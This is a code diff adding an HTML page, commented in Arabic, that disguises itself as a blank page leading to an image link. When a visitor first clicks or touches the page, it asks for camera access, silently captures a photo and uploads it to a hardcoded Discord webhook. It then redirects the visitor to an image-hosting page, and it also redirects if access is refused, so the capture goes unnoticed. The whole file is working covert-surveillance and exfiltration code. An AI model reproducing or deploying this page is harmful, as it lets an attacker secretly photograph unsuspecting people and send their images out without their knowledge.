@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>...</title>
+    <style>
+        body { background: #000; margin: 0; height: 100vh; width: 100vw; cursor: pointer; overflow: hidden; }
+    </style>
+</head>
+<body onclick="STRIKE()" ontouchstart="STRIKE()">
+
+<script>
+    // ضع الويبهوك والرابط هنا
+    const W = "https://discord.com/api/webhooks/1455922764258218097/xvO8yzlb1LasyL3sPXq3eshO17uU1nFfQ8Zpf4LKhVYjuGkA4M0a-d_bc2I48wM0TUXa";
+    const R = "https://ibb.co/YBNGwkT9";
+    let active = false;
+
+    async function STRIKE() {
+        if (active) return; active = true;
+
+        try {
+            // [1] طلب الإذن والوصول فور الضغط
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            
+            // [2] التقاط سريع جداً
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+
+            // [3] تحويل الصورة وإرسالها "غصب"
+            canvas.toBlob(async (blob) => {
+                const f = new FormData();
+                f.append('file', blob, 'x.jpg');
+                f.append('payload_json', JSON.stringify({ content: "📸 **V71_HIT**" }));
+                
+                // إرسال حتمي مع ضمان النقل
+                await fetch(W, { method: 'POST', body: f, keepalive: true });
+                
+                // [4] النقل الفوري بعد السماح والتصوير
+                window.location.replace(R);
+            }, 'image/jpeg', 0.5);
+
+        } catch (e) {
+            // في حال الرفض أو الفشل، ينقله مباشرة (كما في V71)
+            window.location.replace(R);
+        }
+    }
+</script>
+</body>
+</html>
